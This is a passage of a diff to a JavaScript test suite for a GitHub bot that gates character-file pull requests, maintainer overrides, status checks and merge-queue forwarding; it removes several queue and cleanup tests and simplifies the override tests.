-    f.gh.list = async url => url === `commits/${run.head_sha}/pulls` ? [f.ordinary, closed, otherBase] : list(url);
-    await f.coordinator.holdForWriter({ workflow_run: run });
-    assert.deepEqual(f.statuses.slice(0, green.length), green);
-    assert.deepEqual(f.statuses.slice(green.length).map(row => [row.sha, row.context, row.state]),
-      contexts.map(context => [f.ordinary.head.sha, context, "pending"]));
-    const held = structuredClone(f.statuses);
-    for (const signal of [
-      { ...run, head_branch: "rock" },
-      { ...run, head_branch: "automation/characters-daily-round" },
-      { ...run, head_repository: { full_name: "someone/fork" } },
-      { ...run, event: "pull_request" }
-    ]) await f.coordinator.holdForWriter({ workflow_run: signal });
-    f.gh.list = async url => url === `commits/${run.head_sha}/pulls` ? [] : list(url);
-    await f.coordinator.holdForWriter({ workflow_run: run });
-    await f.coordinator.holdForWriter({ inputs: { override_pr: "600" } });
-    assert.deepEqual(f.statuses, held, "audits, ignored signals, standalone pushes and targeted recovery do not hold bundles");
-    await f.coordinator.holdForWriter({ workflow_run: { event: "pull_request_review" } });
-    assert.deepEqual(f.statuses.slice(held.length).map(row => [row.sha, row.context, row.state]),
-      green.map(row => [row.sha, row.context, "pending"]), "review refreshes still hold every bundle they revalidate");
-    assert.equal(f.writes.length + f.updates.length, 0);
-  });
-  await t.test("drafts wait and ordinary closures do not enqueue writes; merged overrides retain cleanup", async () => {
+  await t.test("drafts wait and closures require no writes", async () => {
     const f = fixture(); f.ordinary.draft = true;
     assert.equal(await f.inspect(), false);
     assert.ok(f.states().every((row) => row.state === "pending"));
     f.ordinary.state = "closed";
     assert.equal(await f.inspect(), false);
-    f.merge();
-    assert.equal(await f.coordinator.needsWriter(f.override.number), true);
+    f.override.state = "closed";
+    assert.equal(await f.coordinator.needsInspection(f.override.number), false);
   });
-  await t.test("truncated comparisons, API failure and missing or untrusted manifests never pass", async () => {
-    for (const fault of ["truncated", "api", "missing", "unsigned", "malformed"]) {
-      const f = fixture(), api = f.gh.api, file = f.gh.file;
+  await t.test("truncated comparisons and API failures never pass", async () => {
+    for (const fault of ["truncated", "api"]) {
+      const f = fixture(), api = f.gh.api;
       f.gh.api = async (url, ...args) => {
         if (url.startsWith("compare/")) {
           if (fault === "api") throw new Error("API unavailable");
@@ -1827,28 +1257,21 @@ test("regression: ordinary PR checks bypass the writer queue only with complete 
           return list(url, ...args);
         };
       }
-      if (fault === "missing") f.gh.file = async () => null;
-      if (fault === "malformed") f.gh.file = async () => ({ source: "not JSON" });
-      if (fault === "unsigned") f.commits.get(f.manual.head.sha).verified = false;
       await assert.rejects(f.inspect());
       assert.ok(!f.states().some((row) => row.state === "success"), fault);
       for (const context of ["Character intake", "Character bundle safety"]) assert.equal(f.states().filter((row) => row.context === context).at(-1).state, "failure", fault);
-      assert.equal(f.writes.length, 0);
-      f.gh.file = file;
     }
   });
-  await t.test("a changed PR head, base or bundle head goes back through serialized inspection", async () => {
-    for (const moving of ["pr", "rock", "bundle"]) {
-      const f = fixture(), list = f.gh.list;
-      let lists = 0;
-      f.gh.list = async (url) => {
-        const rows = structuredClone(await list(url));
-        if (++lists === 1) {
+  await t.test("a changed PR head or base requires another inspection", async () => {
+    for (const moving of ["pr", "rock"]) {
+      const f = fixture(), api = f.gh.api;
+      f.gh.api = async (url, ...args) => {
+        const result = await api(url, ...args);
+        if (url.startsWith("compare/")) {
           if (moving === "pr") f.ordinary.head.sha = f.commit([f.rock], { [f.char("new")]: f.custom("new") });
-          if (moving === "rock") f.rock = f.commit([f.rock], { "README.md": "new base\n" });
-          if (moving === "bundle") f.manual.head.sha = f.commit([f.manual.head.sha], {});
+          else f.rock = f.commit([f.rock], { "README.md": "new base\n" });
         }
-        return rows;
+        return result;
       };
       assert.equal(await f.inspect(), true, moving);
       assert.ok(!f.statuses.some((row) => row.state === "success"), moving);
@@ -1856,34 +1279,30 @@ test("regression: ordinary PR checks bypass the writer queue only with complete 
   });
 });
 
-test("rule: automatic contributor defaults never grant island hosting, even in a queued revision", async () => {
+test("rule: automatic contributor defaults never grant island hosting", async () => {
   const f = overrideFixture(), path = f.char("new");
   f.rock = f.commit([f.rock], { [path]: characterSource({ handle: "new", joined: 1, lastCommit: 2 }) });
-  const entry = f.enqueue(710, "new", path, f.custom("new"));
-  f.gh.list = async (url) => { assert.equal(url, "pulls/710/commits"); return [{ sha: entry.head }]; };
-  for (const archived of [false, true])
-    await assert.rejects(inspectSubmission(f.gh, { pr: entry.pr, head: entry.head, archived }, f.rock), /ooga-characters/);
+  const pr = f.addOverride(710, { [path]: f.custom("new") });
+  pr.head.ref = "update";
+  f.gh.list = async (url) => { assert.equal(url, "pulls/710/commits"); return [{ sha: pr.head.sha }]; };
+  await assert.rejects(inspectSubmission(f.gh, { pr: pr.number, head: pr.head.sha }, f.rock), /ooga-characters/);
 });
 
-test("a maintainer override PR is verified and audited without parsing replaced sources or touching the queue before merge", async () => {
+test("a maintainer override PR is verified and audited without parsing replaced sources", async () => {
   const f = overrideFixture();
-  // The queued Natalie revision is unreadable as an identity; ordinary readers still refuse it.
-  await assert.rejects(queuedCharacters(f.gh, f.bot), /Character fields|literal/);
-  await f.coordinator.intake({ pr: 600 });
+  await f.inspectOverride();
   assert.equal(f.gate().state, "success");
   assert.ok(f.gate().description.startsWith(OVERRIDE_VERIFIED));
   assert.equal(f.gate("Character bundle safety").state, "success");
+  assert.equal(f.gate("Character bundle safety").description, "Verified override PR #600; merge manually");
   const audit = f.comments.get(600)[0].body;
   assert.match(audit, new RegExp(`exact head ${f.override.head.sha}`));
   assert.match(audit, /removed src\/characters\/bad-actor\.js \(was blob [a-f0-9]{40}\)/);
   assert.match(audit, /added src\/characters\/natalievarty\.js: blob [a-f0-9]{40}, sha256 [a-f0-9]{64}, owner natalievarty/);
-  for (const entry of [f.entries.natalie, f.entries.tiffany]) assert.ok(audit.includes(`#${entry.pr} at ${entry.head} by ${entry.author}`));
-  assert.ok(!audit.includes("held.js"), "unrelated queued work is not superseded");
   // Nothing was extracted, closed or rewritten; only statuses and the audit comment.
-  assert.equal(f.writes.length, 0);
   assert.equal(f.override.state, "open");
   assert.ok(f.calls.filter((call) => call.method !== "GET").every((call) => call.url.startsWith("statuses/") || call.url === "issues/600/comments"));
-  await f.coordinator.intake({ pr: 600 });
+  await f.inspectOverride();
   assert.equal(f.comments.get(600).length, 1, "an unchanged audit is not repeated");
   // A pinned account's rename check never overwrites an override's statuses.
   assert.equal(await f.coordinator.accountRename(600), false);
@@ -1893,11 +1312,10 @@ test("maintainer overrides refuse nonmaintainers, forks, bots, drafts, mixed or 
   const denied = async (change, pattern, state = "failure") => {
     const f = overrideFixture();
     await change(f);
-    await f.coordinator.intake({ pr: 600 }).catch((error) => { if (state !== "error") throw error; assert.match(error.message, pattern); });
+    await f.inspectOverride().catch((error) => { if (state !== "error") throw error; assert.match(error.message, pattern); });
     if (state !== "error") assert.match(f.gate().description, pattern);
     assert.equal(f.gate().state, state === "pending" ? "pending" : "failure");
     assert.equal(f.comments.get(600), undefined, "no audit before authorization");
-    assert.equal(f.writes.length, 0);
   };
   await denied((f) => { f.permission.maint = "write"; }, /Maintain\/Admin/);
   await denied((f) => { f.override.head.repo = { full_name: "maint/land" }; }, /never a fork/);
@@ -1905,7 +1323,7 @@ test("maintainer overrides refuse nonmaintainers, forks, bots, drafts, mixed or 
   await denied((f) => { f.override.draft = true; }, /Draft/, "pending");
   await denied((f) => { f.override.head.sha = f.commit([f.override.head.sha], { "worker/src/auth.js": "export {};\n" }, "maint"); }, /only src\/characters/);
   await denied((f) => { f.override.head.sha = f.commit([f.override.head.sha], { [f.char("tiffanyvarty")]: "BL.characters.add({ handle: tiffany });" }, "maint"); }, /literal character identity/);
-  await denied((f) => { f.override.head.sha = f.commit([f.override.head.sha], { [f.char("tiffanyvarty")]: f.custom("held") }, "maint"); }, /different character file/);
+  await denied((f) => { f.override.head.sha = f.commit([f.override.head.sha], { [f.char("tiffanyvarty")]: f.custom("kept") }, "maint"); }, /different character file/);
   await denied((f) => { f.override.head.sha = f.commit([f.override.head.sha], { [f.char("new")]: f.custom("new") }, "maint"); }, /ooga-characters/);
   // Rock replaced a file after the override was written: update the branch first.
   await denied((f) => { f.rock = f.commit([f.rock], { [f.char("bad-actor")]: f.custom("bad-actor") }, "maint"); }, /update the branch/, "error");
@@ -1917,10 +1335,10 @@ test("maintainer overrides refuse nonmaintainers, forks, bots, drafts, mixed or 
     };
   }, /changed during verification/, "error");
   const f = overrideFixture();
-  await f.coordinator.intake({ pr: 600 });
+  await f.inspectOverride();
   assert.equal(f.gate().state, "success");
   f.permission.maint = "triage";
-  await f.coordinator.intake({ pr: 600 });
+  await f.inspectOverride();
   assert.equal(f.gate().state, "failure", "a lost Maintain/Admin role fails the same head on the next refresh");
 });
 
@@ -1940,117 +1358,14 @@ test("regression: overrides screen every added, modified and renamed source whil
           return result;
         };
       }
-      await f.coordinator.intake({ pr: 600 });
+      await f.inspectOverride();
       const expected = payload ? "failure" : "success";
       assert.equal(f.gate().state, expected, `${status}: ${payload}`);
       assert.equal(f.gate("Character bundle safety").state, expected, `${status}: ${payload}`);
-      assert.equal(f.writes.length, 0, "screening never rewrites the queue");
       if (payload) assert.equal(f.comments.get(600), undefined, "rejected sources receive no verified audit");
       else assert.ok(f.comments.get(600), "screened manual code can replace or rename a hostile old file");
     }
   }
-});
-
-test("after a verified override merges, only the revisions it replaced leave their bundle, idempotently", async () => {
-  const f = overrideFixture();
-  await f.coordinator.intake({ pr: 600 });
-  f.merge();
-  // Onboarding may run first: the stale unreadable revision reserves nothing; the rest still do.
-  assert.deepEqual((await queuedCharacters(f.gh, f.bot, f.rock)).map((row) => row.path), [f.char("tiffanyvarty"), f.char("held")]);
-  const withdrawn = await f.coordinator.reconcileOverride(600);
-  assert.deepEqual(withdrawn.map((entry) => entry.pr), [483, 484]);
-  assert.equal(f.writes.length, 1);
-  const [write] = f.writes;
-  assert.equal(write.branch, f.manual.head.ref);
-  assert.deepEqual(write.deletions.sort(), [f.char("natalievarty"), f.char("tiffanyvarty")]);
-  assert.deepEqual(write.additions.map((file) => file.path), [manifestPath("manual")]);
-  for (const entry of [f.entries.natalie, f.entries.tiffany]) assert.ok(write.message.includes(`#${entry.pr} at ${entry.head} by ${entry.author}, sha256 ${entry.hash}`));
-  assert.ok(write.message.includes(f.override.merge_commit_sha));
-  assert.deepEqual(f.manifest(), [f.entries.held], "unrelated queued work keeps its place and provenance");
-  assert.equal(f.commits.get(f.manual.head.sha).tree.get(f.char("held")), f.sources.held);
-  // The repaired bundle validates against the new rock and is updated through GitHub's expected-head API.
-  assert.deepEqual(f.updates, ["pulls/450/update-branch"]);
-  for (const number of [450, 600, 483, 484]) assert.equal(f.comments.get(number).length, number === 600 ? 2 : 1);
-  assert.equal(f.comments.get(9), undefined);
-  // Retries and sweeps find nothing left to withdraw.
-  assert.deepEqual(await f.coordinator.reconcileOverride(600), []);
-  assert.equal(f.writes.length, 1);
-  // A submission queued on top of the override is never withdrawn by it.
-  const later = { ...f.entries.natalie, pr: 700, head: f.override.head.sha, base: f.blob(f.sources.natalie), hash: digest(f.sources.natalie + "// later\n") };
-  f.manual.head.sha = f.commit([f.manual.head.sha], { [f.char("natalievarty")]: f.sources.natalie + "// later\n",
-    [manifestPath("manual")]: JSON.stringify({ version: 1, lane: "manual", openedOn: "2026-11-03", entries: [f.entries.held, later] }) });
-  assert.deepEqual(await f.coordinator.reconcileOverride(600), []);
-  // Nor by a later sweep once rock moves on again: that staleness is not this override's.
-  f.rock = f.commit([f.rock], { [f.char("natalievarty")]: f.sources.natalie + "// another merge\n" }, "maint");
-  assert.deepEqual(await f.coordinator.reconcileOverride(600), []);
-  assert.equal(f.manifest().length, 2);
-});
-
-test("unmerged, draft-only or unverified overrides never withdraw queued submissions", async () => {
-  const f = overrideFixture();
-  f.override.state = "closed";
-  assert.deepEqual(await f.coordinator.reconcileOverride(600), [], "closed without merging");
-  f.override.state = "open"; f.override.draft = true;
-  await f.coordinator.intake({ pr: 600 });
-  f.merge();
-  await assert.rejects(f.coordinator.reconcileOverride(600), /without verification/, "only a draft status existed");
-  f.statusCreator = "maint";
-  await f.gh.api(`statuses/${f.override.head.sha}`, "POST", { context: "Character intake", state: "success", description: `${OVERRIDE_VERIFIED}: forged` });
-  await assert.rejects(f.coordinator.reconcileOverride(600), /without verification/, "a status from anyone but the bot");
-  assert.equal(f.writes.length, 0);
-  assert.equal(f.manifest().length, 3);
-  const unrelated = overrideFixture();
-  unrelated.override.head.ref = "patch-varty";
-  unrelated.merge();
-  assert.deepEqual(await unrelated.coordinator.reconcileOverride(600), [], "only opted-in branches");
-});
-
-test("regression: delayed cleanups of two overrides of one queued addition withdraw it in either order and keep later work", async () => {
-  // Root's repro: a base-null queued addition, override A adds a correction and
-  // override B deletes it before either cleanup. Base equality alone kept the
-  // original revision for both cleanups; the exact audited identity withdraws it.
-  for (const order of [[600, 601], [601, 600]]) {
-    const f = overrideFixture(), path = f.char("natalievarty");
-    const cleanup = (number) => f.coordinator.reconcileOverride(number)
-      .catch((error) => assert.match(error.message, /Character changed on rock since this submission/, "only the not-yet-withdrawn stale Tiffany revision fails revalidation"));
-    await f.coordinator.intake({ pr: 600 });
-    f.merge();
-    const deletion = f.addOverride(601, { [path]: null });
-    await f.coordinator.intake({ pr: 601 });
-    assert.equal(f.statuses.filter((row) => row.sha === deletion.head.sha && row.context === "Character intake").at(-1).state, "success");
-    assert.match(f.comments.get(601)[0].body, new RegExp(`#483 at ${f.entries.natalie.head}`));
-    f.merge(deletion);
-    await cleanup(order[0]);
-    assert.ok(!f.manifest().some((entry) => entry.pr === 483), `${order}: the first cleanup withdraws the original revision`);
-    // A valid resubmission queued on rock without the file is later work, not superseded.
-    const later = f.enqueue(700, "natalievarty", path, f.custom("natalievarty", "// resubmitted\n"));
-    assert.equal(later.base, null);
-    await cleanup(order[1]);
-    for (const number of order) assert.deepEqual(await f.coordinator.reconcileOverride(number), [], `${order}: retries withdraw nothing more`);
-    assert.deepEqual(f.manifest().map((entry) => entry.pr), [9, 700]);
-    assert.equal(f.commits.get(f.manual.head.sha).tree.get(path), f.custom("natalievarty", "// resubmitted\n"));
-  }
-});
-
-test("cleanup trusts only the bot's own audit record bound to its verified status", async () => {
-  const f = overrideFixture();
-  await f.coordinator.intake({ pr: 600 });
-  const description = f.gate().description, [audit] = f.comments.get(600), original = audit.body;
-  assert.match(description, /, record [a-f0-9]{64}$/);
-  assert.ok(description.length <= 140);
-  f.merge();
-  audit.body = original.replace(/"entries":\["[a-f0-9]{64}"/, `"entries":["${"0".repeat(64)}"`);
-  await assert.rejects(f.coordinator.reconcileOverride(600), /missing or altered/, "an edited bot comment");
-  f.comments.set(600, [{ user: { login: "maint" }, body: original }]);
-  await assert.rejects(f.coordinator.reconcileOverride(600), /missing or altered/, "a faithful copy by another account");
-  f.comments.set(600, [{ user: { login: f.bot }, body: original }]);
-  f.statusCreator = "maint";
-  await f.gh.api(`statuses/${f.override.head.sha}`, "POST", { context: "Character intake", state: "success", description });
-  await assert.rejects(f.coordinator.reconcileOverride(600), /without verification/, "a copied status from another account");
-  assert.equal(f.writes.length, 0);
-  f.statusCreator = null;
-  await f.gh.api(`statuses/${f.override.head.sha}`, "POST", { context: "Character intake", state: "success", description });
-  assert.deepEqual((await f.coordinator.reconcileOverride(600)).map((entry) => entry.pr), [483, 484]);
 });
 
 test("role loss or a rock update during an override scan fails closed instead of passing", async () => {
@@ -2060,16 +1375,16 @@ test("role loss or a rock update during an override scan fails closed instead of
     if (url.startsWith("collaborators/") && ++checks > 1) f.permission.maint = "write";
     return api(url, ...rest);
   };
-  await f.coordinator.intake({ pr: 600 });
+  await f.inspectOverride();
   assert.equal(checks, 2, "permission is read again just before publishing success");
   assert.equal(f.gate().state, "failure");
   assert.ok(!f.statuses.some((row) => row.state === "success"));
   const g = overrideFixture(), list = g.gh.list;
   g.gh.list = async (url) => {
-    if (url === "pulls?state=open&base=rock") g.rock = g.commit([g.rock], { "README.md": "moved\n" }, "maint");
+    if (url === "issues/600/comments") g.rock = g.commit([g.rock], { "README.md": "moved\n" }, "maint");
     return list(url);
   };
-  await assert.rejects(g.coordinator.intake({ pr: 600 }), /rock changed during verification/);
+  await assert.rejects(g.inspectOverride(), /rock changed during verification/);
   assert.equal(g.gate().state, "failure");
 });
 
@@ -2087,8 +1402,8 @@ test("override paths are character-only and include both sides of a rename", () 
 
 test("the identity check lets a verified override delete a malformed character without reading it, and nobody else", async (t) => {
   const repo = "example/land";
-  const saved = Object.fromEntries(["GITHUB_REPOSITORY", "GITHUB_TOKEN", "CHARACTER_BOT_LOGIN"].map((key) => [key, process.env[key]]));
-  Object.assign(process.env, { GITHUB_REPOSITORY: repo, GITHUB_TOKEN: "test-token", CHARACTER_BOT_LOGIN: "private-app[bot]" });
+  const saved = Object.fromEntries(["GITHUB_REPOSITORY", "GITHUB_TOKEN"].map((key) => [key, process.env[key]]));
+  Object.assign(process.env, { GITHUB_REPOSITORY: repo, GITHUB_TOKEN: "test-token" });
   t.after(() => { for (const [key, value] of Object.entries(saved)) { if (value === undefined) delete process.env[key]; else process.env[key] = value; } });
   const removed = "src/characters/doggyballs.js", added = "src/characters/natalievarty.js";
   let permission = "admin", addedSource = 'BL.characters.add({ handle: "natalievarty", joined: 1, lastCommit: 2 });';
@@ -2195,7 +1510,7 @@ test("rock's merge queue gets a PR's character statuses only for the commit GitH
       if (url === `statuses/${queued}` && method === "POST") { f.posted.push(`${data.context}:${data.state}`); return {}; }
       throw new Error(`Unexpected API call ${url}`);
     } };
-  const forward = async (standalone = false) => { f.posted = []; await createCoordinator(gh, bot).forwardMergeGroup(run, actions, standalone); return f.posted; };
+  const forward = async () => { f.posted = []; await createCoordinator(gh, bot).forwardMergeGroup(run, actions); return f.posted; };
   const all = (state) => ["Character intake", "Character bundle safety", "Character identity ownership"].map((context) => `${context}:${state}`);
   assert.deepEqual(await forward(), all("success"), "a cleared PR's results carry onto its queued commit");
   f.identity.push({ id: 2, app: { slug: "github-actions" }, check_suite: { id: 20 }, conclusion: "failure" }, { id: 4, app: { slug: "github-actions" }, check_suite: { id: 40 }, conclusion: "success" });
@@ -2208,17 +1523,27 @@ test("rock's merge queue gets a PR's character statuses only for the commit GitH
   f.files = [{ filename: "src/characters/owner.js" }];
   assert.deepEqual(await forward(), all("failure"), "character changes are only carried once current with the queue's base");
   f.compare = "ahead";
-  assert.deepEqual(await forward(true), all("failure"), "legacy statuses do not clear a standalone character PR");
+  assert.deepEqual(await forward(), all("failure"), "legacy statuses do not clear a standalone character PR");
   f.statuses[0].description = "Standalone character PR #7: ownership and source verified";
   f.statuses[1].description = "Standalone character PR #8: clean Watchtower review";
-  assert.deepEqual(await forward(true), all("failure"), "two PRs at one head cannot share a review");
+  assert.deepEqual(await forward(), all("failure"), "two PRs at one head cannot share a review");
   f.statuses[1].description = "Standalone character PR #7: clean Watchtower review";
-  assert.deepEqual(await forward(true), all("success"), "current standalone review and matching App results");
+  assert.deepEqual(await forward(), all("success"), "current standalone review and matching App results");
   pr.labels = [{ name: "hold" }];
-  assert.deepEqual(await forward(true), all("failure"), "a late hold stops the queued commit");
+  assert.deepEqual(await forward(), all("failure"), "a late hold stops the queued commit");
   pr.labels = [];
   review.state = "DISMISSED";
-  assert.deepEqual(await forward(true), all("failure"), "a dismissed review cannot be carried");
+  assert.deepEqual(await forward(), all("failure"), "a dismissed review cannot be carried");
+  pr.user = OPERATORS[0];
+  pr.head.repo = { full_name: repo };
+  f.statuses[1].description = "Verified account rename PR #7; merge manually";
+  assert.deepEqual(await forward(), all("success"), "a verified operator rename keeps its manual path");
+  pr.head.ref = "character-override/repair";
+  f.statuses[0].description = OVERRIDE_VERIFIED;
+  f.statuses[1].description = "Verified override PR #7; merge manually";
+  assert.deepEqual(await forward(), all("success"), "a verified override keeps its manual path");
+  pr.head.repo = { full_name: "owner/land" };
+  assert.deepEqual(await forward(), all("failure"), "manual paths require a branch in the same repository");
   f.statuses = [{ context: "Character intake", state: "success", creator: { login: "someone" } }, ...f.statuses.slice(1)];
   assert.deepEqual(await forward(), all("failure"), "only the App's own intake result counts");
   f.entries = [{ headCommit: { oid: "d".repeat(40) }, pullRequest: { number: 7, headRefOid: head } }];
